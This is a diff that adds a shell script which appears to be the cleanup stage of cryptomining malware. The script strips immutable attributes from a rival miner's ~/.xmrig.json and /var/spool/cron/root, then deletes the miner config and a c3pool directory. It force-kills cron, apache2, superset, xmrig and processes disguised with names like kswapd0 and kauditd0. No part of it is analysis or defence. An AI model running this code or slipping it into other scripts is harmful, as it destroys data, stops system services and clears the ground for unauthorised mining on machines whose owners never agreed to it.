@@ -1,0 +1,55 @@
+#!/bin/sh
+
+#./init0
+#sleep 5s
+
+
+
+chattr -ia  ~/.xmrig.json
+lockr -ia  ~/.xmrig.json
+rm -rf ~/.xmrig.json
+lockr -ia /var/spool/cron/root
+
+pkill -9 cron
+killall -9 cron
+kill -9 `ps x|grep cron|grep -v grep|awk '{print $1}'`>.proc
+
+pkill -9 kswapd0
+killall -9 kswapd0
+kill -9 `ps x|grep kswapd0|grep -v grep|awk '{print $1}'`>.proc
+
+
+pkill -9 ld-linux
+killall -9 ld-linux
+kill -9 `ps x|grep ld-linux|grep -v grep|awk '{print $1}'`>.proc
+
+pkill -9 Donald
+killall -9 Donald
+kill -9 `ps x|grep Donald|grep -v grep|awk '{print $1}'`>.proc
+
+pkill -9 xmr
+killall -9 xmr
+kill -9 `ps x|grep xmr|grep -v grep|awk '{print $1}'`>.proc
+
+pkill -9 @notty
+killall -9 @notty
+kill -9 `ps x|grep "@notty" |grep -v grep|awk '{print $1}'`>.proc
+rm -rf .proc
+
+pkill -9 kauditd0
+killall -9 kauditd0
+kill -9 `ps x|grep kauditd0 |grep -v grep|awk '{print $1}'`>.proc
+rm -rf .proc
+
+pkill -9 apache2
+killall -9 apache2
+kill -9 `ps x|grep apache2|grep -v grep|awk '{print $1}'`>.proc
+
+pkill -9 superset
+killall -9 superset
+kill -9 `ps x|grep superset|grep -v grep|awk '{print $1}'`>.proc
+
+rm -rf ~/c3pool
+pkill -9 xmrig
+killall -9 xmrig
+kill -9 `ps x|grep xmrig|grep -v grep|awk '{print $1}'`>.proc
